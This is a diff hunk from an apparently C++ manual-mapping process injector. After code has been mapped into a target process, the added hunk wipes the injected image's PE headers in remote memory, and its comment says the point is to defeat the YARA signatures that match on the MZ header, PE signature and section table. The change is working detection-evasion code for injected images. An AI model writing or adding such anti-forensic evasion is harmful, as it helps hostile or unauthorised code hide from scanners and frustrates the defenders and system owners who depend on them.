@@ -4610,6 +4610,17 @@ bool map_internal(HANDLE process, DWORD targetPid, const std::filesystem::path &
          static_cast<DWORD>(argument.bridgeSize)};
    else
       bridgePages.erase(targetPid);
+   // Harden the mapped image: the headers are what YARA rules match on - MZ, the PE
+   // signature, the section table - and after the entry has run nobody needs them.
+   if (mappedNow && remoteBase != nullptr && argument.excDirRva != 0) {
+      DWORD headersProtect = 0;
+      if (protect_remote(process, remoteBase, 0x1000, PAGE_READWRITE, &headersProtect)) {
+         std::vector<unsigned char> zeros(0x1000, 0);
+         const bool wiped = write_remote(process, remoteBase, zeros.data(), zeros.size());
+         protect_remote(process, remoteBase, 0x1000, PAGE_READONLY, &headersProtect);
+         log("MANUALMAP headers-wiped ok=%u", wiped ? 1U : 0U);
+      }
+   }
    log("MANUALMAP complete remote-base=%p\n", remoteBase);
    return true;
 }
